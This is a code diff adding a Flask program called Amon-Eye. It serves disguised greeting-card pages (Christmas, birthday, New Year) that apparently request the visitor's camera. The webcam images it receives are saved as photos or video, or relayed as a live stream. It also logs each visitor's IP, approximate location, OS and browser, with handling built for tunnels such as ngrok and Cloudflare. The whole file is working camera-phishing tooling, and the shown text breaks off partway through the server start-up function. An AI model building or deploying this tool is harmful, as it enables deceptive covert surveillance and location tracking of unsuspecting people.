@@ -1,0 +1,1149 @@
+# Import base64 to decode the image text sent by the browser into real bytes.
+import base64
+# Import ipaddress to detect private and local IP addresses.
+import ipaddress
+# Import json to parse the geolocation service answer.
+import json
+# Import logging to silence the default Werkzeug request logs.
+import logging
+# Import os to create folders and build file paths.
+import os
+# Import re to find HTML tags when inserting the disclaimer or capture script.
+import re
+# Import sys to detect a real terminal and write animation frames directly.
+import sys
+# Import threading to share the latest live frame safely between request threads.
+import threading
+# Import time to add small delays for the terminal animations and the live stream.
+import time
+# Import urllib.request to ask a geolocation service about the visitor's IP.
+import urllib.request
+# Import datetime to build unique filenames with the current date and time.
+from datetime import datetime
+# Import flask.cli to hide the default Flask startup banner.
+import flask.cli as flask_cli
+# Import Flask (the app), Response (streaming) and render_template / request (HTML pages and data).
+from flask import Flask, Response, render_template, request
+
+# Create the Flask application instance.
+app = Flask(__name__)
+# Reload templates on every request so a template change applies without restarting the server.
+app.jinja_env.auto_reload = True
+# Silence the default Werkzeug request logs (Amon-Eye prints its own readable lines).
+logging.getLogger("werkzeug").setLevel(logging.ERROR)
+# Hide Flask's default startup banner (Amon-Eye prints its own launch screen).
+flask_cli.show_server_banner = lambda *args, **kwargs: None
+
+# Active server mode: "images" (JPEG captures), "video" (WebM recording) or "live" (live stream).
+MODE = "images"
+# Target delay in milliseconds between two live frames sent by the browser (~10 fps).
+LIVE_INTERVAL_MS = 70
+# Width of the live frames in pixels (smaller than image captures for a faster stream).
+LIVE_WIDTH = 480
+# Height of the live frames in pixels.
+LIVE_HEIGHT = 360
+# JPEG quality (0 to 1) used for live frames: lower means smaller and faster.
+LIVE_QUALITY = 0.55
+# Human-readable labels for the three server modes.
+MODE_LABELS = {
+    # Image capture mode saves one JPEG per second in the capture folder.
+    "images": "Image capture (1 JPEG per second -> captures/)",
+    # Video recording mode saves one WebM video file in the capture folder.
+    "video": "Video recording (WebM -> captures/)",
+    # Live stream mode sends frames to the /live viewer page without saving them.
+    "live": "Live stream (watch at /live)",
+}
+
+# Number of captures received since the server started (shown in the terminal).
+CAPTURE_COUNT = 0
+# Cache of IP -> location strings to avoid looking up the same IP twice.
+GEO_CACHE = {}
+# Latest JPEG frame received in live mode (None until the first frame arrives).
+LIVE_FRAME = None
+# Version counter increased each time a new live frame arrives.
+LIVE_ID = 0
+# Condition variable that protects LIVE_FRAME / LIVE_ID and wakes stream viewers instantly.
+LIVE_COND = threading.Condition()
+# Current video recording filename in video mode (None when no recording is active).
+VIDEO_FILE = None
+# Total number of bytes written for the current video recording.
+VIDEO_SIZE = 0
+
+# Social links shown in the About section.
+YOUTUBE_URL = "https://www.youtube.com/@Imhotek7"
+# WhatsApp community link for "Les Architectes".
+WHATSAPP_URL = "https://chat.whatsapp.com/GPCe3d3OgPG4gzY1g155ZD"
+# Discord server link for "Les Architectes".
+DISCORD_URL = "https://discord.gg/xQjdqTBzGs"
+
+# Default port for the local Flask server (can be changed from the menu).
+PORT = 3333
+# Default folder where captured images are stored (can be changed from the menu).
+CAPTURE_DIR = "captures"
+# Create the captures folder if it does not exist yet (no error if it already exists).
+os.makedirs(CAPTURE_DIR, exist_ok=True)
+
+# Path of the HTML page served by Flask on "/" (replaced when a template is chosen).
+TEMPLATE_FILE = os.path.join("templates", "index.html")
+# Folder that stores the built-in templates written for Amon-Eye.
+PRESETS_DIR = os.path.join("templates", "presets")
+# List of built-in templates: each entry is (file name without .html, display label).
+PRESETS = [
+    # Default showcase template (the original Hacking Environment page).
+    ("default", "Default - Hacking Environment"),
+    # Christmas template: Merry Christmas page with falling snow.
+    ("christmas", "Merry Christmas"),
+    # Birthday template: Happy Birthday page with falling confetti.
+    ("birthday", "Happy Birthday"),
+    # New Year template: Happy New Year page with twinkling stars.
+    ("new_year", "Happy New Year"),
+]
+
+# Enable animations only when the output is a real terminal (not a pipe or a file).
+ANIMATIONS = sys.stdout.isatty()
+# ANSI reset code to return to the normal terminal color.
+RESET = "\033[0m"
+# ANSI bold code to make text brighter.
+BOLD = "\033[1m"
+# Red accent color (#ff4d5c) used for the banner and menu numbers.
+RED = "\033[38;2;255;77;92m"
+# Darker red color (#e11d2e) for subtle accents.
+DARK_RED = "\033[38;2;225;29;46m"
+# Teal color (#2dd4bf) used for success messages and the author credit.
+TEAL = "\033[38;2;45;212;191m"
+# Light text color (#f4f4f7) used for normal menu text.
+TEXT = "\033[38;2;244;244;247m"
+# Muted grey color (#9898a8) used for secondary information.
+MUTED = "\033[38;2;152;152;168m"
+# Amber color (#fbbf24) used for warnings and reminders.
+AMBER = "\033[38;2;251;191;36m"
+# White color used for the moving light sweep across the banner.
+WHITE = "\033[38;2;255;255;255m"
+
+# Block-letter banner for the "AMON-EYE" terminal menu (Omarchy-style big logo).
+BANNER = r"""
+   ████   ██   ██   ████   ██   ██        ██████  ██   ██  ██████
+  ██  ██  ███ ███  ██  ██  ███  ██        ██      ██   ██  ██
+  ██  ██  ███████  ██  ██  ████ ██        ██       ██ ██   ██
+  ██████  ██ █ ██  ██  ██  ██ ████  ████  █████     ███    █████
+  ██  ██  ██   ██  ██  ██  ██  ███        ██         █     ██
+  ██  ██  ██   ██  ██  ██  ██   ██        ██         █     ██
+  ██  ██  ██   ██   ████   ██   ██        ██████     █     ██████
+"""
+# Store the banner as a list of lines so the animation can draw it line by line.
+BANNER_LINES = BANNER.strip("\n").splitlines()
+# Width of the banner in characters (all banner lines have the same width).
+BANNER_WIDTH = max(len(line) for line in BANNER_LINES)
+# Text of the version and author credit line.
+CREDIT = "[v0.1]  Created by Imhotek7 | The Architect"
+# Spaces used to center the credit line under the banner.
+CREDIT_PAD = " " * max(0, (BANNER_WIDTH - len(CREDIT)) // 2)
+# Muted separator line sized to match the banner width.
+SEPARATOR = "  " + "-" * max(0, BANNER_WIDTH - 2)
+
+# Detect which template is currently installed by comparing file contents.
+def detect_template():
+    # Check that the served index.html exists.
+    if not os.path.isfile(TEMPLATE_FILE):
+        # Fall back to the default label when the file is missing.
+        return "Default - Hacking Environment"
+    # Read the current templates/index.html content.
+    with open(TEMPLATE_FILE, "r", encoding="utf-8", errors="replace") as f:
+        # Store the current page content for comparison.
+        current = f.read()
+    # Compare the current page with every built-in preset.
+    for key, label in PRESETS:
+        # Build the path of the preset file inside templates/presets/.
+        source = os.path.join(PRESETS_DIR, key + ".html")
+        # Skip the preset if its file does not exist.
+        if not os.path.isfile(source):
+            # Try the next preset.
+            continue
+        # Read the preset file content.
+        with open(source, "r", encoding="utf-8", errors="replace") as f:
+            # Store the preset content for comparison.
+            preset = f.read()
+        # Return the label when the page matches this preset exactly.
+        if current == preset:
+            # Found the installed preset.
+            return label
+    # No preset matched, so the page is a custom imported template.
+    return "Custom"
+
+# Label of the template currently installed in templates/index.html.
+ACTIVE_TEMPLATE = detect_template()
+
+# Get the visitor's real IP address, including behind a tunnel or proxy.
+def get_client_ip():
+    # Read the Cloudflare header first (used by cloudflared tunnels).
+    ip = request.headers.get("CF-Connecting-IP", "").strip()
+    # Return it when it is present.
+    if ip:
+        # Cloudflare gives the visitor's public IP address directly.
+        return ip
+    # Read the X-Forwarded-For header (used by ngrok and other proxies).
+    forwarded = request.headers.get("X-Forwarded-For", "").strip()
+    # Return only the first address of the comma-separated list.
+    if forwarded:
+        # The first entry is the visitor's address.
+        return forwarded.split(",")[0].strip()
+    # Fall back to the direct connection address (works on the local network).
+    return request.remote_addr or "unknown"
+
+# Look up an approximate location (city, region, country) from an IP address.
+def get_location(ip):
+    # Try to parse the IP address to detect local or private addresses.
+    try:
+        # Parse the IP address text.
+        addr = ipaddress.ip_address(ip)
+        # Private, loopback and reserved addresses cannot be geolocated.
+        if addr.is_private or addr.is_loopback or addr.is_reserved:
+            # Return a clear label for local visitors.
+            return "Local network"
+    # If the IP text cannot be parsed, treat it as unknown.
+    except ValueError:
+        # Return Unknown for invalid IP addresses.
+        return "Unknown"
+    # Return the cached location when this IP was already looked up.
+    if ip in GEO_CACHE:
+        # Avoid asking the service again for the same IP.
+        return GEO_CACHE[ip]
+    # Ask the free ip-api.com service for the city, region and country.
+    try:
+        # Build the lookup URL with only the needed fields.
+        url = "http://ip-api.com/json/" + ip + "?fields=status,city,regionName,country,countryCode"
+        # Open the URL and wait at most 3 seconds for the answer.
+        with urllib.request.urlopen(url, timeout=3) as response:
+            # Decode and parse the JSON answer.
+            data = json.loads(response.read().decode("utf-8"))
+        # Build a readable location only when the lookup succeeded.
+        if data.get("status") == "success":
+            # Collect city, region and country, keeping only non-empty values.
+            parts = [data.get("city", ""), data.get("regionName", ""), data.get("country", "")]
+            # Join the non-empty parts with commas, or use Unknown.
+            location = ", ".join(p for p in parts if p) or "Unknown"
+        # Use Unknown when the service could not locate this IP.
+        else:
+            # The service answered but had no location for this address.
+            location = "Unknown"
+    # Catch any network error so the server never crashes because of geolocation.
+    except Exception:
+        # Use Unknown when the service is unreachable or too slow.
+        location = "Unknown"
+    # Remember the result for this IP.
+    GEO_CACHE[ip] = location
+    # Return the location string.
+    return location
+
+# Guess the visitor's operating system from the User-Agent header.
+def get_os(user_agent):
+    # Read the User-Agent text, or an empty string when it is missing.
+    ua = user_agent or ""
+    # Windows 10 and 11 both report "Windows NT 10.0".
+    if "Windows NT 10.0" in ua:
+        # Return the Windows 10/11 label.
+        return "Windows 10/11"
+    # Windows 8.1 reports "Windows NT 6.3".
+    if "Windows NT 6.3" in ua:
+        # Return the Windows 8.1 label.
+        return "Windows 8.1"
+    # Windows 8 reports "Windows NT 6.2".
+    if "Windows NT 6.2" in ua:
+        # Return the Windows 8 label.
+        return "Windows 8"
+    # Windows 7 reports "Windows NT 6.1".
+    if "Windows NT 6.1" in ua:
+        # Return the Windows 7 label.
+        return "Windows 7"
+    # Any other Windows version still contains "Windows".
+    if "Windows" in ua:
+        # Return a generic Windows label.
+        return "Windows"
+    # Android devices contain "Android" in the User-Agent.
+    if "Android" in ua:
+        # Return the Android label.
+        return "Android"
+    # iPhone and iPad devices contain "iPhone" or "iPad".
+    if "iPhone" in ua or "iPad" in ua:
+        # Return the iOS label.
+        return "iOS"
+    # Mac computers contain "Macintosh".
+    if "Macintosh" in ua:
+        # Return the macOS label.
+        return "macOS"
+    # ChromeOS devices contain "CrOS".
+    if "CrOS" in ua:
+        # Return the ChromeOS label.
+        return "ChromeOS"
+    # Most other Linux devices contain "Linux".
+    if "Linux" in ua:
+        # Return the Linux label.
+        return "Linux"
+    # Fall back when the operating system is unknown.
+    return "Unknown OS"
+
+# Guess the visitor's browser from the User-Agent header.
+def get_browser(user_agent):
+    # Read the User-Agent text, or an empty string when it is missing.
+    ua = user_agent or ""
+    # Microsoft Edge sends "Edg/" in its User-Agent.
+    if "Edg/" in ua:
+        # Return the Edge label.
+        return "Edge"
+    # Opera sends "OPR/" in its User-Agent.
+    if "OPR/" in ua:
+        # Return the Opera label.
+        return "Opera"
+    # Chrome sends "Chrome/" but Chromium sends "Chromium/" instead.
+    if "Chrome/" in ua and "Chromium" not in ua:
+        # Return the Chrome label.
+        return "Chrome"
+    # Chromium sends "Chromium/" in its User-Agent.
+    if "Chromium/" in ua:
+        # Return the Chromium label.
+        return "Chromium"
+    # Firefox sends "Firefox/" in its User-Agent.
+    if "Firefox/" in ua:
+        # Return the Firefox label.
+        return "Firefox"
+    # Safari sends "Safari/" (and not Chrome, which was checked before).
+    if "Safari/" in ua:
+        # Return the Safari label.
+        return "Safari"
+    # Command-line tools like curl send "curl/" in their User-Agent.
+    if "curl/" in ua:
+        # Return the curl label.
+        return "curl"
+    # Fall back when the browser is unknown.
+    return "Unknown browser"
+
+# Print who opened the page: IP address, approximate location, OS and browser.
+def log_visit():
+    # Get the visitor's IP address.
+    ip = get_client_ip()
+    # Get the approximate location from the IP address.
+    location = get_location(ip)
+    # Read the browser User-Agent header.
+    user_agent = request.headers.get("User-Agent", "")
+    # Guess the operating system from the User-Agent.
+    os_name = get_os(user_agent)
+    # Guess the browser from the User-Agent.
+    browser = get_browser(user_agent)
+    # Print the visit line with IP, location, OS and browser, pushed immediately.
+    print(TEAL + "[visit]" + RESET + " IP " + BOLD + ip + RESET + " | location: " + location + " | OS: " + os_name + " | browser: " + browser, flush=True)
+
+# Register the "/" URL: the showcase page that requests the camera and starts capture.
+@app.route("/")
+# Function called when a browser opens "/".
+def home():
+    # Print the visitor's IP, location, OS and browser before serving the page.
+    log_visit()
+    # Send the templates/index.html page back to the browser.
+    return render_template("index.html")
+
+# Register the "/frame" URL: receives one JPEG frame per second (POST requests only).
+@app.route("/frame", methods=["POST"])
+# Function called when the browser sends a frame to "/frame".
+def frame():
+    # Tell Python that we are modifying the global counter and live-frame variables.
+    global CAPTURE_COUNT, LIVE_FRAME, LIVE_ID
+    # Read the request content type to know if the frame is raw JPEG bytes or JSON base64.
+    content_type = (request.content_type or "").lower()
+    # Live mode sends the JPEG directly as the request body (faster, no base64 overhead).
+    if content_type.startswith("image/"):
+        # Read the raw JPEG bytes sent in the request body.
+        raw = request.get_data()
+        # Check that the raw body is not empty and looks like a JPEG image.
+        if not raw or not raw.startswith(b"\xff\xd8"):
+            # Return an error message with HTTP status 400 (bad request).
+            return {"ok": False, "error": "invalid image"}, 400
+    # Image mode sends a JSON body containing a base64 data URL.
+    else:
+        # Read the JSON body sent by fetch; use an empty dict if the JSON is missing or invalid.
+        data = request.get_json(silent=True) or {}
+        # Get the "image" field from the JSON; use an empty string if the field is missing.
+        image = data.get("image", "")
+        # Check that the image text is a valid data URL with a comma before the payload.
+        if not image.startswith("data:image/") or "," not in image:
+            # Return an error message with HTTP status 400 (bad request).
+            return {"ok": False, "error": "invalid image"}, 400
+        # Remove the "data:image/jpeg;base64," prefix and keep only the base64 text.
+        encoded = image.split(",", 1)[1]
+        # Decode the base64 text into real JPEG bytes.
+        raw = base64.b64decode(encoded)
+    # In live mode, keep the frame in memory for the /live viewer (nothing is saved).
+    if MODE == "live":
+        # Store the frame and wake every waiting /stream viewer immediately.
+        with LIVE_COND:
+            # Save the latest JPEG bytes.
+            LIVE_FRAME = raw
+            # Increase the version number by one.
+            LIVE_ID += 1
+            # Wake all stream threads so they send the new frame right away.
+            LIVE_COND.notify_all()
+        # Return success without creating any file on disk.
+        return {"ok": True, "live": True}
+    # Refuse image frames when the server is in video recording mode.
+    if MODE != "images":
+        # Return a conflict error (HTTP 409) with a clear message.
+        return {"ok": False, "error": "image capture is not active"}, 409
+    # Build a unique filename using the current date and time (down to microseconds).
+    filename = "capture-" + datetime.now().strftime("%Y%m%d-%H%M%S-%f") + ".jpg"
+    # Build the full path to the file: <CAPTURE_DIR>/<filename>.
+    path = os.path.join(CAPTURE_DIR, filename)
+    # Open the file in binary write mode ("wb") and name it f.
+    with open(path, "wb") as f:
+        # Write the decoded JPEG bytes into the file.
+        f.write(raw)
+    # Increase the capture counter by one for each image received.
+    CAPTURE_COUNT += 1
+    # Print a readable capture line instead of the raw HTTP request log.
+    print(TEAL + "[capture]" + RESET + " captures received " + MUTED + "-> " + filename + f" (total: {CAPTURE_COUNT})" + RESET, flush=True)
+    # Return success and the filename so the browser can display the name if needed.
+    return {"ok": True, "file": filename}
+
+# Return the active server mode and live stream settings to the browser script.
+@app.route("/api/mode")
+# Function called when camera.js asks which mode is active.
+def api_mode():
+    # Send the current mode key and the live stream settings (interval, size, quality).
+    return {
+        "mode": MODE,
+        "live_interval_ms": LIVE_INTERVAL_MS,
+        "live_width": LIVE_WIDTH,
+        "live_height": LIVE_HEIGHT,
+        "live_quality": LIVE_QUALITY,
+    }
+
+# Yield the latest live JPEG frame forever as a multipart MJPEG stream.
+def stream_frames():
+    # Start with an invalid version so the first available frame is sent immediately.
+    last_id = -1
+    # Keep the connection open and send each new frame as soon as it arrives.
+    while True:
+        # Wait until a new frame is available, then read it safely under the condition lock.
+        with LIVE_COND:
+            # Sleep until the frame version changes (re-check after spurious wakeups).
+            while LIVE_FRAME is None or LIVE_ID == last_id:
+                # Wait up to one second, then re-check the condition.
+                LIVE_COND.wait(timeout=1.0)
+            # Get the latest JPEG bytes.
+            jpeg = LIVE_FRAME
+            # Get the current frame version number.
+            frame_id = LIVE_ID
+        # Build one multipart part with headers, JPEG bytes and boundary.
+        yield (b"--frame\r\n" b"Content-Type: image/jpeg\r\n" + f"Content-Length: {len(jpeg)}\r\n\r\n".encode("ascii") + jpeg + b"\r\n")
+        # Remember this version so the same frame is not sent twice.
+        last_id = frame_id
+
+# Register the "/live" URL: the live viewer page for the streaming mode.
+@app.route("/live")
+# Function called when a viewer opens "/live".
+def live_page():
+    # Print the visitor's IP, location, OS and browser before serving the page.
+    log_visit()
+    # Tell the terminal that someone opened the live viewer page.
+    print(TEAL + "[live]" + RESET + " viewer opened /live " + MUTED + f"(mode: {MODE})" + RESET, flush=True)
+    # Send the templates/live.html page back to the browser.
+    return render_template("live.html")
+
+# Register the "/stream" URL: the MJPEG stream shown by the /live page.
+@app.route("/stream")
+# Function called when the live viewer page requests the video stream.
+def stream():
+    # Return a continuous multipart MJPEG response built from the latest frames.
+    return Response(stream_frames(), mimetype="multipart/x-mixed-replace; boundary=frame", headers={"Cache-Control": "no-cache"})
+
+# Register the "/video/start" URL: starts a new video recording file.
+@app.route("/video/start", methods=["POST"])
+# Function called by camera.js when MediaRecorder starts recording.
+def video_start():
+    # Tell Python that we are modifying the global video session variables.
+    global VIDEO_FILE, VIDEO_SIZE
+    # Read the optional JSON body to know the recorder MIME type.
+    data = request.get_json(silent=True) or {}
+    # Read the MIME type sent by the browser.
+    mime = str(data.get("mime", ""))
+    # Use .mp4 when the browser records MP4, otherwise .webm.
+    ext = "mp4" if "mp4" in mime.lower() else "webm"
+    # Build a unique filename with the current date and time.
+    filename = "video-" + datetime.now().strftime("%Y%m%d-%H%M%S-%f") + "." + ext
+    # Build the full path inside the capture folder.
+    path = os.path.join(CAPTURE_DIR, filename)
+    # Create an empty file so the recording exists even before the first chunk.
+    with open(path, "wb") as f:
+        # Nothing to write yet, the file is just created.
+        pass
+    # Remember the current recording filename.
+    VIDEO_FILE = filename
+    # Reset the size counter for this new recording.
+    VIDEO_SIZE = 0
+    # Print a readable line when a new recording starts.
+    print(TEAL + "[video]" + RESET + " recording started " + MUTED + "-> " + path + RESET, flush=True)
+    # Return the filename so the browser can show it on the page.
+    return {"ok": True, "file": filename}
+
+# Register the "/video/chunk" URL: appends one binary chunk to the recording.
+@app.route("/video/chunk", methods=["POST"])
+# Function called by camera.js every second with a new video chunk.
+def video_chunk():
+    # Tell Python that we are modifying the global VIDEO_SIZE variable.
+    global VIDEO_SIZE
+    # Refuse chunks when no recording is active.
+    if not VIDEO_FILE:
+        # Return a conflict error (HTTP 409) with a clear message.
+        return {"ok": False, "error": "no active recording"}, 409
+    # Read the JSON body sent by the browser.
+    data = request.get_json(silent=True) or {}
+    # Get the base64 chunk text, or an empty string when it is missing.
+    chunk = data.get("chunk", "")
+    # Check that the chunk is a non-empty string.
+    if not isinstance(chunk, str) or not chunk:
+        # Return an error message with HTTP status 400 (bad request).
+        return {"ok": False, "error": "empty chunk"}, 400
+    # Try to decode the base64 text into binary video bytes.
+    try:
+        # Decode the base64 chunk into raw bytes.
+        raw = base64.b64decode(chunk)
+    # Return a clean error when the chunk is not valid base64.
+    except Exception:
+        # Return an error message with HTTP status 400 (bad request).
+        return {"ok": False, "error": "invalid chunk"}, 400
+    # Build the path of the current recording file.
+    path = os.path.join(CAPTURE_DIR, VIDEO_FILE)
+    # Append the binary chunk to the recording file.
+    with open(path, "ab") as f:
+        # Write the chunk bytes at the end of the file.
+        f.write(raw)
+    # Add the chunk size to the total recording size.
+    VIDEO_SIZE += len(raw)
+    # Return the current size so the browser can show the progress.
+    return {"ok": True, "size": VIDEO_SIZE}
+
+# Register the "/video/stop" URL: closes the current video recording.
+@app.route("/video/stop", methods=["POST"])
+# Function called by camera.js when MediaRecorder stops.
+def video_stop():
+    # Tell Python that we are modifying the global video session variables.
+    global VIDEO_FILE, VIDEO_SIZE
+    # Refuse to stop when no recording is active.
+    if not VIDEO_FILE:
+        # Return a conflict error (HTTP 409) with a clear message.
+        return {"ok": False, "error": "no active recording"}, 409
+    # Keep the filename in a local variable before resetting the global.
+    filename = VIDEO_FILE
+    # Keep the final size in a local variable before resetting the global.
+    size = VIDEO_SIZE
+    # Reset the video session so the next recording starts cleanly.
+    VIDEO_FILE = None
+    # Reset the size counter for the next recording.
+    VIDEO_SIZE = 0
+    # Print a readable line when the recording is complete.
+    print(TEAL + "[video]" + RESET + " recording saved " + MUTED + "-> " + os.path.join(CAPTURE_DIR, filename) + f" ({size} bytes)" + RESET, flush=True)
+    # Return the filename and final size to the browser.
+    return {"ok": True, "file": filename, "size": size}
+
+# Clear the terminal screen and move the cursor to the top left.
+def clear_screen():
+    # Only use the ANSI clear code when running in a real terminal.
+    if ANIMATIONS:
+        # ANSI escape: clear the whole screen and move the cursor to row 1, column 1.
+        print("\033[2J\033[H", end="")
+
+# Print the static banner, credit and separator (no animation).
+def print_header():
+    # Print the ASCII art in bold red.
+    print(RED + BOLD + BANNER + RESET)
+    # Print the version and author credit in teal, centered under the banner.
+    print(TEAL + CREDIT_PAD + CREDIT + RESET)
+    # Print a separator line in muted grey, sized like the banner.
+    print(MUTED + SEPARATOR + RESET)
+
+# Draw an animated progress bar with a label, a color, a duration and a prefix.
+def animate_bar(label, color, duration, prefix="[boot]"):
+    # Number of cells in the progress bar.
+    width = 20
+    # Print a full static bar when animations are disabled (pipe, file, test).
+    if not ANIMATIONS:
+        # Print the label followed by a full bar at 100%.
+        print(MUTED + f"{prefix} {label}" + RESET + " " + color + "[" + "█" * width + "]" + RESET + " 100%")
+        # Stop the function here.
+        return
+    # Number of frames: one frame for every possible fill level.
+    frames = width + 1
+    # Delay between two frames so the whole animation lasts "duration" seconds.
+    delay = duration / frames
+    # Loop through every fill level from 0 to 20 cells.
+    for step in range(frames):
+        # Text for the filled part of the bar.
+        filled = "█" * step
+        # Text for the empty part of the bar.
+        empty = "░" * (width - step)
+        # Percentage shown at the right of the bar.
+        percent = int(step / width * 100)
+        # Rewrite the current line with the updated bar and percentage.
+        sys.stdout.write("\r\033[2K" + MUTED + f"{prefix} {label}" + RESET + " " + color + "[" + filled + RESET + MUTED + empty + RESET + color + f"] {percent:3d}%" + RESET)
+        # Push the frame to the terminal immediately.
+        sys.stdout.flush()
+        # Wait before drawing the next frame.
+        time.sleep(delay)
+    # Move the cursor to the next line once the bar is complete.
+    print()
+
+# Print the menu lines one by one with a small delay for a smooth reveal.
+def animate_menu(lines):
+    # Loop through every menu line.
+    for line in lines:
+        # Print the current line.
+        print(line)
+        # Add a tiny pause only when animations are enabled.
+        if ANIMATIONS:
+            # Short delay to give the menu a smooth typing feel.
+            time.sleep(0.045)
+
+# Play the full startup animation: boot bars, banner reveal and light sweep.
+def play_intro():
+    # Clear the screen before starting the boot sequence.
+    clear_screen()
+    # Print the static header when animations are disabled.
+    if not ANIMATIONS:
+        # Print banner, credit and separator without any animation.
+        print_header()
+        # Stop the intro here.
+        return
+    # Hide the terminal cursor while the animation is running.
+    print("\033[?25l", end="")
+    # Print the first boot message in muted grey.
+    print(MUTED + "[boot] initializing Amon-Eye core..." + RESET, flush=True)
+    # Wait briefly so the boot line can be read.
+    time.sleep(0.25)
+    # Animate the first progress bar (browser tools).
+    animate_bar("loading browser tools", TEAL, 0.55)
+    # Animate the second progress bar (local server engine).
+    animate_bar("arming local server ", RED, 0.45)
+    # Leave an empty line before the banner.
+    print()
+    # Reveal the banner one line at a time.
+    for line in BANNER_LINES:
+        # Print one banner line in bold red.
+        print(RED + BOLD + line + RESET)
+        # Wait a little before printing the next line.
+        time.sleep(0.045)
+    # Move a white highlight from left to right across the banner.
+    for pos in range(-4, BANNER_WIDTH + 4, 2):
+        # Move the cursor up to the first banner line.
+        sys.stdout.write(f"\033[{len(BANNER_LINES)}A")
+        # Redraw every banner line with the current highlight position.
+        for line in BANNER_LINES:
+            # Start with an empty colored line.
+            out = ""
+            # Color each character depending on its distance from the highlight.
+            for i, ch in enumerate(line):
+                # White inside the moving window, red everywhere else.
+                out += (WHITE + BOLD if abs(i - pos) <= 3 else RED + BOLD) + ch
+            # Clear the line, write the recolored line and go to the next one.
+            sys.stdout.write("\033[2K" + out + RESET + "\n")
+        # Push the frame to the terminal.
+        sys.stdout.flush()
+        # Wait a little before moving the highlight again.
+        time.sleep(0.03)
+    # Move the cursor back up to the first banner line for the final draw.
+    sys.stdout.write(f"\033[{len(BANNER_LINES)}A")
+    # Redraw each banner line cleanly without the highlight.
+    for line in BANNER_LINES:
+        # Clear the line and print the final bold red version.
+        sys.stdout.write("\033[2K" + RED + BOLD + line + RESET + "\n")
+    # Push the final banner to the terminal.
+    sys.stdout.flush()
+    # Sweep a white highlight across the credit line too.
+    for pos in range(-4, len(CREDIT) + 4, 2):
+        # Start with an empty colored credit line.
+        out = ""
+        # Color each character depending on its distance from the highlight.
+        for i, ch in enumerate(CREDIT):
+            # White inside the moving window, teal everywhere else.
+            out += (WHITE + BOLD if abs(i - pos) <= 3 else TEAL) + ch
+        # Rewrite the credit line on the same terminal row.
+        sys.stdout.write("\r" + CREDIT_PAD + out + RESET)
+        # Push the frame to the terminal.
+        sys.stdout.flush()
+        # Wait a little before moving the highlight again.
+        time.sleep(0.025)
+    # Write the final clean credit line and move to the next line.
+    sys.stdout.write("\r" + CREDIT_PAD + TEAL + CREDIT + RESET + "\n")
+    # Print the muted separator under the credit.
+    print(MUTED + SEPARATOR + RESET)
+    # Show the terminal cursor again.
+    print("\033[?25h", end="", flush=True)
+
+# Display the menu with its options and current settings.
+def show_menu():
+    # Build the list of menu lines first so they can be revealed one by one.
+    lines = [
+        # Blank line before the question.
+        "",
+        # Question asking the user to choose an option.
+        TEXT + "[?] Choose an option:" + RESET,
+        # Blank line after the question.
+        "",
+        # Option 1: start the Flask server with the current port.
+        RED + "[1]" + RESET + " Start server " + MUTED + f"(http://127.0.0.1:{PORT})" + RESET,
+        # Option 2: list the captured images.
+        RED + "[2]" + RESET + " List captures",
+        # Option 3: change the server port.
+        RED + "[3]" + RESET + " Change port " + MUTED + f"(current: {PORT})" + RESET,
+        # Option 4: change the capture directory.
+        RED + "[4]" + RESET + " Change capture directory " + MUTED + f"(current: {CAPTURE_DIR})" + RESET,
+        # Option 5: change the showcase template from the built-in presets.
+        RED + "[5]" + RESET + " Change template " + MUTED + f"(current: {ACTIVE_TEMPLATE})" + RESET,
+        # Option 6: import the user's own index.html as the showcase template.
+        RED + "[6]" + RESET + " Import template " + MUTED + "(your own index.html)" + RESET,
+        # Option a: display information about the tool.
+        RED + "[a]" + RESET + " About",
+        # Option 0: exit the program.
+        RED + "[0]" + RESET + " Exit",
+        # Blank line after the options.
+        "",
+    ]
+    # Print the menu lines with the smooth reveal animation.
+    animate_menu(lines)
+
+# Draw the screen again: clear, print the header and reveal the menu.
+def draw_menu():
+    # Clear the terminal before drawing the menu.
+    clear_screen()
+    # Print the static banner, credit and separator.
+    print_header()
+    # Print the menu options with the reveal animation.
+    show_menu()
+
+# Play the launch animation before starting the Flask server.
+def ignite_server():
+    # Clear the screen for a clean launch sequence.
+    clear_screen()
+    # Print the banner header.
+    print_header()
+    # Print the launch title in bold teal.
+    print(TEAL + BOLD + "\n  [>] Igniting Amon-Eye server core..." + RESET)
+    # Animate a progress bar for the Flask engine startup.
+    animate_bar("starting Flask engine", RED, 0.65, "[core]")
+    # Print the active template so the user knows which page is served.
+    print(MUTED + f"  [page] template: {ACTIVE_TEMPLATE}" + RESET)
+    # Print the selected capture mode in light text.
+    print(TEXT + f"  [mode] {MODE_LABELS.get(MODE, MODE)}" + RESET)
+    # Print the local URL where the server is now listening.
+    print(TEAL + f"\n  [ok] Amon-Eye online -> http://127.0.0.1:{PORT}/" + RESET)
+    # Print the live viewer link only when live stream mode is active.
+    if MODE == "live":
+        # Tell the user where to watch the live camera stream.
+        print(TEAL + f"  [ok] live viewer link -> http://127.0.0.1:{PORT}/live" + RESET)
+        # Explain that the camera page must stay open on the device being watched.
+        print(MUTED + "  Keep the camera page open on the device, then open /live in another tab or share the /live link." + RESET)
+    # Tell the user how to stop the server and come back to the menu.
+    print(MUTED + "  Press CTRL+C to stop the server and return to the menu.\n" + RESET)
+
+# Show the server mode submenu and return the chosen mode key (or None to cancel).
+def choose_mode():
+    # Clear the screen so the submenu is shown alone.
+    clear_screen()
+    # Print the banner and separator.
+    print_header()
+    # Print the submenu title in bold teal.
+    print(TEAL + BOLD + "\n  [>] Start server — choose a capture mode\n" + RESET)
+    # Print option 1: image capture mode.
+    print(RED + "[1]" + RESET + " Image capture " + MUTED + "(1 JPEG per second -> " + CAPTURE_DIR + "/)" + RESET)
+    # Print option 2: video recording mode.
+    print(RED + "[2]" + RESET + " Video recording " + MUTED + "(WebM video -> " + CAPTURE_DIR + "/)" + RESET)
+    # Print option 3: live stream mode.
+    print(RED + "[3]" + RESET + " Live stream " + MUTED + "(watch live at http://127.0.0.1:" + str(PORT) + "/live)" + RESET)
+    # Print option 0: back to the main menu.
+    print(RED + "[0]" + RESET + " Back\n")
+    # Ask the user to type a mode number.
+    choice = input(RED + BOLD + "mode" + MUTED + " $" + RESET + " ").strip().lower()
+    # Map the typed number to a mode key.
+    modes = {"1": "images", "2": "video", "3": "live"}
+    # Return the chosen mode key, or None when cancelled or invalid.
+    return modes.get(choice)
+
+# Ask for the server mode, save it in MODE and start the Flask server.
+def start_server_flow():
+    # Tell Python that we are modifying the global MODE variable.
+    global MODE
+    # Show the mode submenu and get the user's choice.
+    selected = choose_mode()
+    # Return to the main menu when the user cancelled or typed an invalid option.
+    if not selected:
+        # Print a muted message when no valid mode was chosen.
+        print(MUTED + "\nNo change." + RESET)
+        # Stop the flow here.
+        return
